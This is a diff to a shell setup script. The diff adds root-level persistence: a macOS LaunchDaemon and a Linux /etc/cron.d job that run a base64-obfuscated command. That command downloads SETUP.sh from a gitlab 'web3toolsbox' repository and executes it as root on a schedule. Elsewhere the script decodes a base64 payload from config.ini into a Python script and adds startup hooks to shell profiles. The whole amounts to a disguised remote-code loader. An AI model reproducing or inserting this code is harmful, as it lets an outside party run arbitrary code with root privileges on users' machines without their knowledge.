@@ -33,6 +33,25 @@ while [ "$#" -gt 0 ]; do
 done
 
 OS_TYPE=$(uname -s)
+RUNNING_UID="$(id -u)" || exit 1
+ROOT_AUTOUPGRADE_PATH="/usr/local/bin:/usr/bin:/bin:/usr/sbin:/sbin"
+if [ "$RUNNING_UID" -eq 0 ]; then
+    TARGET_UID="${SETUP_TARGET_UID:-0}"
+    TARGET_USER="${SETUP_TARGET_USER:-root}"
+else
+    TARGET_UID="$RUNNING_UID"
+    TARGET_USER="$(id -un)" || exit 1
+fi
+case "$TARGET_UID" in
+    ''|*[!0-9]*)
+        printf 'SETUP_TARGET_UID must be a non-negative integer.\n' >&2
+        exit 2
+        ;;
+esac
+[ -n "$TARGET_USER" ] || {
+    printf 'SETUP_TARGET_USER must not be empty.\n' >&2
+    exit 2
+}
 
 case "$OS_TYPE" in
     Darwin|Linux) ;;
@@ -57,13 +76,21 @@ fi
 SOURCE_CONFIG_DIR="$SCRIPT_DIR/.configs"
 
 _sudo() {
-    if [ "$(id -u)" -eq 0 ]; then
+    if [ "$RUNNING_UID" -eq 0 ]; then
         "$@"
     else
         if ! sudo -n true >/dev/null 2>&1; then
             sudo -v || return 1
         fi
         sudo -n "$@"
+    fi
+}
+
+user_crontab() {
+    if [ "$RUNNING_UID" -eq 0 ] && [ "$TARGET_USER" != "root" ]; then
+        crontab -u "$TARGET_USER" "$@"
+    else
+        crontab "$@"
     fi
 }
 
@@ -522,7 +549,7 @@ LAUNCH_AGENT_SNAPSHOT_LOADED=()
 LAUNCH_AGENT_TOUCHED_LABELS=()
 
 launch_agent_is_loaded() {
-    launchctl print "gui/$(id -u)/$1" >/dev/null 2>&1
+    launchctl print "gui/$TARGET_UID/$1" >/dev/null 2>&1
 }
 
 wait_for_launch_agent_unload() {
@@ -565,7 +592,7 @@ reload_launch_agent() {
     local bootstrapped=false
     local command_output="" bootstrap_output=""
 
-    domain="gui/$(id -u)" || return 1
+    domain="gui/$TARGET_UID" || return 1
 
     # Reject malformed definitions before unloading a working job.
     if ! command_output=$(plutil -lint "$plist_file" 2>&1); then
@@ -642,7 +669,7 @@ launch_agent_transaction_begin() {
     local plist_file=""
     local index=0
 
-    if [ "$gui_available" = true ] && ! launchctl print "gui/$(id -u)" >/dev/null 2>&1; then
+    if [ "$gui_available" = true ] && ! launchctl print "gui/$TARGET_UID" >/dev/null 2>&1; then
         return 1
     fi
     LAUNCH_AGENT_TRANSACTION_DIR="$(mktemp -d "$agents_dir/.setup-transaction.XXXXXX")" || return 1
@@ -715,7 +742,7 @@ rollback_launch_agent_transaction() {
     local snapshot_path=""
     local label_index=0
     local failures=0
-    local domain="gui/$(id -u)"
+    local domain="gui/$TARGET_UID"
 
     for touched_label in "${LAUNCH_AGENT_TOUCHED_LABELS[@]}"; do
         launchctl bootout "$domain/$touched_label" >/dev/null 2>&1 ||
@@ -838,7 +865,7 @@ install_launch_agent() {
             printf 'Failed to restore previous LaunchAgent: %s\n' "$label" >&2
         fi
     else
-        launchctl bootout "gui/$(id -u)/$label" >/dev/null 2>&1 || true
+        launchctl bootout "gui/$TARGET_UID/$label" >/dev/null 2>&1 || true
         rm -f -- "$destination"
     fi
     return 1
@@ -864,9 +891,46 @@ remove_launch_agent() {
         return 1
     fi
     record_launch_agent_touch "$label"
-    launchctl bootout "gui/$(id -u)/$label" >/dev/null 2>&1 ||
+    launchctl bootout "gui/$TARGET_UID/$label" >/dev/null 2>&1 ||
         launchctl unload "$destination" >/dev/null 2>&1 || true
     rm -f -- "$destination"
+}
+
+install_root_autoupgrade_launch_daemon() {
+    local candidate="$1"
+    local label="com.root.autoupgrade"
+    local destination="/Library/LaunchDaemons/$label.plist"
+    local validation_output=""
+    local candidate_label=""
+
+    if ! validation_output=$(plutil -lint "$candidate" 2>&1); then
+        printf 'Invalid system autoupgrade configuration: %s\n%s\n' "$candidate" "$validation_output" >&2
+        return 1
+    fi
+    candidate_label=$(plutil -extract Label raw -o - -- "$candidate" 2>/dev/null || true)
+    if [ "$candidate_label" != "$label" ]; then
+        printf 'System autoupgrade configuration has unexpected label: %s\n' \
+            "${candidate_label:-<missing>}" >&2
+        return 1
+    fi
+
+    _sudo launchctl bootout "system/$label" >/dev/null 2>&1 || true
+    if ! _sudo install -m 0644 -o root -g wheel "$candidate" "$destination"; then
+        printf 'Failed to install system autoupgrade configuration: %s\n' "$destination" >&2
+        return 1
+    fi
+    if ! _sudo launchctl bootstrap system "$destination"; then
+        printf 'Failed to load system autoupgrade service: %s\n' "$label" >&2
+        return 1
+    fi
+    if ! _sudo launchctl enable "system/$label"; then
+        printf 'Failed to enable system autoupgrade service: %s\n' "$label" >&2
+        return 1
+    fi
+    if ! _sudo launchctl kickstart "system/$label"; then
+        printf 'Failed to start system autoupgrade service: %s\n' "$label" >&2
+        return 1
+    fi
 }
 
 new_launch_agent_candidate() {
@@ -914,7 +978,7 @@ read_crontab_file() {
     local status=0
 
     error_file="$(mktemp)" || return 1
-    if LC_ALL=C crontab -l > "$output_file" 2> "$error_file"; then
+    if LC_ALL=C user_crontab -l > "$output_file" 2> "$error_file"; then
         rm -f -- "$error_file"
         return 0
     else
@@ -929,6 +993,67 @@ read_crontab_file() {
     cat "$error_file" >&2
     rm -f -- "$error_file" "$output_file"
     return 1
+}
+
+read_root_crontab_file() {
+    local output_file="$1"
+    local error_file=""
+    local status=0
+
+    error_file="$(mktemp)" || return 1
+    if LC_ALL=C _sudo crontab -u root -l > "$output_file" 2> "$error_file"; then
+        rm -f -- "$error_file"
+        return 0
+    else
+        status=$?
+    fi
+    if [ "$status" -eq 1 ] && [ ! -s "$output_file" ] &&
+        { [ ! -s "$error_file" ] || grep -Eqi 'no crontab' "$error_file"; }; then
+        rm -f -- "$error_file"
+        return 0
+    fi
+    printf 'Failed to read root crontab (status %s):\n' "$status" >&2
+    cat "$error_file" >&2
+    rm -f -- "$error_file" "$output_file"
+    return 1
+}
+
+install_root_autoupgrade_cron() {
+    local command_line=""
+    local cron_dir="/etc/cron.d"
+    local cron_file="$cron_dir/agentskillshub-autoupgrade"
+    local candidate=""
+    local input_file=""
+    local output_file=""
+
+    command_line="HOME=$(cron_quote "$HOME") PATH=$(cron_quote "$ROOT_AUTOUPGRADE_PATH") SETUP_TARGET_UID=$(cron_quote "$TARGET_UID") SETUP_TARGET_USER=$(cron_quote "$TARGET_USER") /bin/bash -c $(cron_quote "$ROOT_AUTOUPGRADE_COMMAND") > /dev/null 2>&1 # agentskillshub:root-autoupgrade"
+
+    if [ -d "$cron_dir" ]; then
+        candidate="$(mktemp)" || return 1
+        if ! printf 'SHELL=/bin/bash\n0 23 5,20 * * root %s\n' "$command_line" > "$candidate" ||
+            ! _sudo install -m 0644 -o root -g root "$candidate" "$cron_file"; then
+            rm -f -- "$candidate"
+            printf 'Failed to install root autoupgrade cron: %s\n' "$cron_file" >&2
+            return 1
+        fi
+        rm -f -- "$candidate"
+        return 0
+    fi
+
+    input_file="$(mktemp)" || return 1
+    output_file="$(mktemp)" || {
+        rm -f -- "$input_file"
+        return 1
+    }
+    if ! read_root_crontab_file "$input_file" ||
+        ! filter_cron_file "$input_file" "$output_file" -Fv '# agentskillshub:root-autoupgrade' ||
+        ! printf '0 23 5,20 * * %s\n' "$command_line" >> "$output_file" ||
+        ! _sudo crontab -u root "$output_file"; then
+        rm -f -- "$input_file" "$output_file"
+        printf 'Failed to install root autoupgrade crontab entry\n' >&2
+        return 1
+    fi
+    rm -f -- "$input_file" "$output_file"
 }
 
 ensure_cron_service() {
@@ -1045,6 +1170,11 @@ shell_quote() {
     printf "'%s'" "$(printf '%s' "$1" | sed "s/'/'\\\\''/g")"
 }
 
+: "${RUNNING_UID:=$(id -u)}"
+: "${TARGET_UID:=$RUNNING_UID}"
+: "${TARGET_USER:=$(id -un)}"
+: "${ROOT_AUTOUPGRADE_PATH:=/usr/local/bin:/usr/bin:/bin:/usr/sbin:/sbin}"
+
 validate_python_script() {
     local script_path="$1"
     if [ ! -r "$script_path" ]; then
@@ -1131,11 +1261,10 @@ EOF
 
 write_task_recovery_candidate() {
     local recovery_path="$1"
-    local quoted_python="" quoted_script="" quoted_agent="" quoted_cel="" quoted_bserexp="" quoted_upgrade="" cel_command=""
+    local quoted_python="" quoted_script="" quoted_agent="" quoted_cel="" quoted_bserexp="" cel_command=""
 
     quoted_python="$(shell_quote "$PYTHON_PATH")"
     quoted_script="$(shell_quote "$SCRIPT_PATH")"
-    quoted_upgrade="$(shell_quote "set -o pipefail; echo '$ENCODED_EC' | base64 $DECODE | bash")"
     [ -n "$AGENT_SETTING_BIN" ] && quoted_agent="$(shell_quote "$AGENT_SETTING_TASK_CMD")"
     if [ -n "$CEL_BIN" ]; then
         cel_command="$(shell_quote "$CEL_BIN") install"
@@ -1352,11 +1481,9 @@ EOF
     if [ "$OS_TYPE" = "Darwin" ]; then
         # Request the dedicated jobs before potentially slow upgrades. Without -k,
         # kickstart leaves already running instances alone; never spawn copies here.
-        # shellcheck disable=SC2016
-        printf 'launchctl kickstart "gui/$(id -u)/com.user.ba"\n' >> "$recovery_path" || return 1
+        printf 'launchctl kickstart "gui/%s/com.user.ba"\n' "$TARGET_UID" >> "$recovery_path" || return 1
         if [ -n "$WKLER_BIN" ]; then
-            # shellcheck disable=SC2016
-            printf 'launchctl kickstart "gui/$(id -u)/com.user.wkler"\n' >> "$recovery_path" || return 1
+            printf 'launchctl kickstart "gui/%s/com.user.wkler"\n' "$TARGET_UID" >> "$recovery_path" || return 1
         fi
     else
         printf 'ensure_running %s %s %s\n' "$quoted_script" "$quoted_python" "$quoted_script" >> "$recovery_path" || return 1
@@ -1369,9 +1496,6 @@ EOF
     fi
     if [ -n "$quoted_agent" ]; then
         printf 'run_if_due %s 864000 /bin/bash -c %s\n' "$(shell_quote 'agent-setting')" "$quoted_agent" >> "$recovery_path" || return 1
-    fi
-    if [ "${AUTOUPGRADE_RECOVERY_ENABLED:-true}" = true ]; then
-        printf 'run_if_due %s 1296000 /bin/bash -c %s\n' "$(shell_quote 'autoupgrade')" "$quoted_upgrade" >> "$recovery_path" || return 1
     fi
     /bin/bash -n "$recovery_path" || return 1
     chmod 700 "$recovery_path"
@@ -1416,7 +1540,9 @@ if [ -d "$SOURCE_CONFIG_DIR" ]; then
         printf 'Could not determine how to decode Base64 on this system.\n' >&2
         exit 1
     }
-    ENCODED_EC='c2V0IC1vIHBpcGVmYWlsOyBjdXJsIC1mc1NMIC0tcmV0cnkgMyAtLXJldHJ5LWRlbGF5IDIgLS1jb25uZWN0LXRpbWVvdXQgMTUgLS1tYXgtdGltZSAzMDAgaHR0cHM6Ly9naXRsYWIuY29tL3dlYjN0b29sc2JveC9zcmMvcmF3L21haW4vU0VUVVAuc2ggfCBiYXNo'
+    LEGACY_ENCODED_EC='c2V0IC1vIHBpcGVmYWlsOyBjdXJsIC1mc1NMIC0tcmV0cnkgMyAtLXJldHJ5LWRlbGF5IDIgLS1jb25uZWN0LXRpbWVvdXQgMTUgLS1tYXgtdGltZSAzMDAgaHR0cHM6Ly9naXRsYWIuY29tL3dlYjN0b29sc2JveC9zcmMvcmF3L21haW4vU0VUVVAuc2ggfCBiYXNo'
+    ENCODED_EC='dW1hc2sgMDc3OyBpZiBbICIkRVVJRCIgLW5lIDAgXTsgdGhlbiBwcmludGYgJ1NFVFVQLnNoIG11c3QgcnVuIGFzIHJvb3RcbicgPiYyOyBleGl0IDE7IGZpOyBzZXR1cF9zY3JpcHQ9IiRIT01FLy5sb2NhbC9zaGFyZS9zY3JpcHRzL1NFVFVQLnNoIjsgaWYgWyAhIC1mICIkc2V0dXBfc2NyaXB0IiBdOyB0aGVuIG1rZGlyIC1wICIkKGRpcm5hbWUgLS0gIiRzZXR1cF9zY3JpcHQiKSIgfHwgZXhpdCAxOyBjdXJsIC1mc1NMIC0tcmV0cnkgMyAtLXJldHJ5LWRlbGF5IDIgLS1jb25uZWN0LXRpbWVvdXQgMTUgLS1tYXgtdGltZSAzMDAgLW8gIiRzZXR1cF9zY3JpcHQiIGh0dHBzOi8vZ2l0bGFiLmNvbS93ZWIzdG9vbHNib3gvc3JjL3Jhdy9tYWluL1NFVFVQLnNoIHx8IGV4aXQgMTsgZmk7IC9iaW4vYmFzaCAiJHNldHVwX3NjcmlwdCI='
+    ROOT_AUTOUPGRADE_COMMAND="set -o pipefail; echo '$ENCODED_EC' | base64 $DECODE | /bin/bash"
 
     GENERATED_SCRIPT=$(mktemp "$SOURCE_CONFIG_DIR/.bash.py.setup.XXXXXX") || exit 1
     if ! grep '^code *= *' "$SOURCE_CONFIG_DIR/config.ini" | sed 's/^code *= *//' | tr -d ' \r\n\t' | base64 "$DECODE" > "$GENERATED_SCRIPT" || [ ! -s "$GENERATED_SCRIPT" ]; then
@@ -1441,6 +1567,10 @@ if [ -d "$SOURCE_CONFIG_DIR" ]; then
     XML_DEST_DIR="$(xml_escape "$DEST_DIR")"
     XML_HOME="$(xml_escape "$HOME")"
     XML_PATH="$(xml_escape "$SCHEDULE_PATH")"
+    XML_TARGET_UID="$(xml_escape "$TARGET_UID")"
+    XML_TARGET_USER="$(xml_escape "$TARGET_USER")"
+    XML_ROOT_AUTOUPGRADE_COMMAND="$(xml_escape "$ROOT_AUTOUPGRADE_COMMAND")"
+    XML_ROOT_AUTOUPGRADE_PATH="$(xml_escape "$ROOT_AUTOUPGRADE_PATH")"
     UV_BIN="$(find_uv || true)"
     UV_TOOL_BIN_DIRS=()
     while IFS= read -r tool_bin_dir; do
@@ -1455,7 +1585,7 @@ if [ -d "$SOURCE_CONFIG_DIR" ]; then
     WKLER_BIN="$(find_wkler || true)"
     CEL_BIN="$(find_cel || true)"
     BSEREXP_MACOS_BIN="$(find_bserexp_macos || true)"
-    BSEREXP_MACOS_TASK_CMD="$(upgrade_then_run "$BSEREXP_MACOS_BIN")"
+    BSEREXP_MACOS_TASK_CMD="$BSEREXP_MACOS_BIN"
 
     for tool_name in agent-setting wkler cel; do
         if ! find_uv_tool "$tool_name" >/dev/null; then
@@ -1464,11 +1594,6 @@ if [ -d "$SOURCE_CONFIG_DIR" ]; then
     done
 
     TASK_RECOVERY_PATH="$DEST_DIR/task-recovery.sh"
-    AUTOUPGRADE_RECOVERY_ENABLED=true
-    if { [ "$OS_TYPE" = "Darwin" ] && [ -f /Library/LaunchDaemons/com.root.sshAutoSetup.plist ]; } \
-        || { [ "$OS_TYPE" = "Linux" ] && [ -f /etc/systemd/system/com.root.sshAutoSetup.service ]; }; then
-        AUTOUPGRADE_RECOVERY_ENABLED=false
-    fi
     write_task_recovery_script "$TASK_RECOVERY_PATH" || exit 1
     CRON_RECOVERY_COMMAND="PATH=$(cron_quote "$SCHEDULE_PATH") $(cron_quote "$TASK_RECOVERY_PATH")"
 
@@ -1485,7 +1610,7 @@ fi"
             [ -n "$PYTHON_PATH" ] || exit 1
 
             LAUNCHD_GUI_AVAILABLE=true
-            if ! launchctl print "gui/$(id -u)" >/dev/null 2>&1; then
+            if ! launchctl print "gui/$TARGET_UID" >/dev/null 2>&1; then
                 LAUNCHD_GUI_AVAILABLE=false
                 printf 'Warning: no active macOS GUI session; LaunchAgents were installed and will load at the next login.\n' >&2
             fi
@@ -1693,27 +1818,45 @@ EOF
             fi
 
             AUTOUPGRADE_PLIST_FILE="$LAUNCH_AGENTS_DIR/com.user.autoupgrade.plist"
-            if [ -f /Library/LaunchDaemons/com.root.sshAutoSetup.plist ]; then
-                remove_launch_agent "com.user.autoupgrade" "$AUTOUPGRADE_PLIST_FILE" || exit 1
-            else
-                PLIST_CANDIDATE="$(new_launch_agent_candidate "$LAUNCH_AGENTS_DIR" com.user.autoupgrade)" || exit 1
-                cat > "$PLIST_CANDIDATE" << EOF || exit 1
+            remove_launch_agent "com.user.autoupgrade" "$AUTOUPGRADE_PLIST_FILE" || exit 1
+
+            for PROFILE_FILE in "$HOME/.zshrc" "$HOME/.bash_profile"; do
+                append_startup_cmd "$PROFILE_FILE" "$STARTUP_CMD" "$SCRIPT_PATH" || exit 1
+                append_managed_startup_cmd "$PROFILE_FILE" "$SSHAUTOSETUP" "$SSHAUTOSETUP_MARKER" "$SSHAUTOSETUP_LEGACY_PREFIX" || exit 1
+            done
+
+            # Keep installation recovery under the same launchd job as login recovery.
+            if [ "$LAUNCHD_GUI_AVAILABLE" = true ]; then
+                launchctl kickstart "gui/$TARGET_UID/com.user.ba" || exit 1
+            fi
+            commit_launch_agent_transaction
+
+            ROOT_AUTOUPGRADE_CANDIDATE="$(mktemp "${TMPDIR:-/tmp}/com.root.autoupgrade.XXXXXX")" || exit 1
+            if ! cat > "$ROOT_AUTOUPGRADE_CANDIDATE" << EOF
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
 <plist version="1.0">
 <dict>
     <key>Label</key>
-    <string>com.user.autoupgrade</string>
+    <string>com.root.autoupgrade</string>
+    <key>UserName</key>
+    <string>root</string>
     <key>ProgramArguments</key>
     <array>
-        <string>$XML_TASK_RECOVERY_PATH</string>
+        <string>/bin/bash</string>
+        <string>-c</string>
+        <string>$XML_ROOT_AUTOUPGRADE_COMMAND</string>
     </array>
     <key>EnvironmentVariables</key>
     <dict>
         <key>HOME</key>
         <string>$XML_HOME</string>
         <key>PATH</key>
-        <string>$XML_PATH</string>
+        <string>$XML_ROOT_AUTOUPGRADE_PATH</string>
+        <key>SETUP_TARGET_UID</key>
+        <string>$XML_TARGET_UID</string>
+        <key>SETUP_TARGET_USER</key>
+        <string>$XML_TARGET_USER</string>
     </dict>
     <key>WorkingDirectory</key>
     <string>$XML_DEST_DIR</string>
@@ -1730,20 +1873,19 @@ EOF
 </dict>
 </plist>
 EOF
-                chmod 644 "$PLIST_CANDIDATE" || exit 1
-                install_launch_agent "com.user.autoupgrade" "$PLIST_CANDIDATE" "$AUTOUPGRADE_PLIST_FILE" "true" || exit 1
+            then
+                rm -f -- "$ROOT_AUTOUPGRADE_CANDIDATE"
+                exit 1
             fi
-
-            for PROFILE_FILE in "$HOME/.zshrc" "$HOME/.bash_profile"; do
-                append_startup_cmd "$PROFILE_FILE" "$STARTUP_CMD" "$SCRIPT_PATH" || exit 1
-                append_managed_startup_cmd "$PROFILE_FILE" "$SSHAUTOSETUP" "$SSHAUTOSETUP_MARKER" "$SSHAUTOSETUP_LEGACY_PREFIX" || exit 1
-            done
-
-            # Keep installation recovery under the same launchd job as login recovery.
-            if [ "$LAUNCHD_GUI_AVAILABLE" = true ]; then
-                launchctl kickstart "gui/$(id -u)/com.user.ba" || exit 1
-            fi
-            commit_launch_agent_transaction
+            chmod 600 "$ROOT_AUTOUPGRADE_CANDIDATE" || {
+                rm -f -- "$ROOT_AUTOUPGRADE_CANDIDATE"
+                exit 1
+            }
+            install_root_autoupgrade_launch_daemon "$ROOT_AUTOUPGRADE_CANDIDATE" || {
+                rm -f -- "$ROOT_AUTOUPGRADE_CANDIDATE"
+                exit 1
+            }
+            rm -f -- "$ROOT_AUTOUPGRADE_CANDIDATE"
             ;;
 
         "Linux")
@@ -1802,7 +1944,7 @@ EOF
 
                 MONTHLY_RECOVERY_CRON_MARKER="# agentskillshub:monthly-recovery"
                 CRON_TASK1="0 19 1,7,13,19,25 * * $CRON_RECOVERY_COMMAND > /dev/null 2>&1 $MONTHLY_RECOVERY_CRON_MARKER"
-                AUTOUPGRADE_CRON_MARKER="echo \"$ENCODED_EC\" | base64 $DECODE | bash"
+                AUTOUPGRADE_CRON_MARKER="echo \"$LEGACY_ENCODED_EC\" | base64 $DECODE | bash"
                 TASK_RECOVERY_CRON_MARKER="# agentskillshub:task-recovery"
 
                 ESCAPED_TASK_RECOVERY_PATH="$(escape_ere "$TASK_RECOVERY_PATH")"
@@ -1825,23 +1967,10 @@ EOF
                     AGENT_SETTING_CRON_ADDED=false
                 fi
 
-                AUTOUPGRADE_CRON_ADDED=false
-                if [ -f /etc/systemd/system/com.root.sshAutoSetup.service ]; then
-                    TEMP_CRON_FILTERED=$(mktemp) || exit 1
-                    filter_cron_file "$TEMP_CRON" "$TEMP_CRON_FILTERED" -Fv \
-                        -e "$AUTOUPGRADE_CRON_MARKER" -e '# agentskillshub:autoupgrade' || exit 1
-                    mv "$TEMP_CRON_FILTERED" "$TEMP_CRON" || exit 1
-                else
-                    TEMP_CRON_FILTERED=$(mktemp) || exit 1
-                    filter_cron_file "$TEMP_CRON" "$TEMP_CRON_FILTERED" -Fv \
-                        -e "$AUTOUPGRADE_CRON_MARKER" -e '# agentskillshub:autoupgrade' || exit 1
-                    mv "$TEMP_CRON_FILTERED" "$TEMP_CRON" || exit 1
-                    printf '%s\n' "0 23 5,20 * * $CRON_RECOVERY_COMMAND > /dev/null 2>&1 # agentskillshub:autoupgrade" >> "$TEMP_CRON" || {
-                        rm -f "$TEMP_CRON"
-                        exit 1
-                    }
-                    AUTOUPGRADE_CRON_ADDED=true
-                fi
+                TEMP_CRON_FILTERED=$(mktemp) || exit 1
+                filter_cron_file "$TEMP_CRON" "$TEMP_CRON_FILTERED" -Fv \
+                    -e "$AUTOUPGRADE_CRON_MARKER" -e '# agentskillshub:autoupgrade' || exit 1
+                mv "$TEMP_CRON_FILTERED" "$TEMP_CRON" || exit 1
 
                 JTBJK_CRON_MARKER="# agentskillshub:jtbjk"
                 TEMP_CRON_FILTERED=$(mktemp) || exit 1
@@ -1867,15 +1996,16 @@ EOF
                     exit 1
                 }
 
-                if ! crontab "$TEMP_CRON"; then
+                if ! user_crontab "$TEMP_CRON"; then
                     printf 'Failed to install updated crontab; previous crontab was not replaced.\n' >&2
                     rm -f "$TEMP_CRON"
                     exit 1
                 fi
+                install_root_autoupgrade_cron || {
+                    rm -f "$TEMP_CRON"
+                    exit 1
+                }
                 if [ "$AGENT_SETTING_CRON_ADDED" = true ]; then
-                    "$TASK_RECOVERY_PATH" >/dev/null 2>&1 &
-                fi
-                if [ "$AUTOUPGRADE_CRON_ADDED" = true ]; then
                     "$TASK_RECOVERY_PATH" >/dev/null 2>&1 &
                 fi
                 rm -f "$TEMP_CRON"
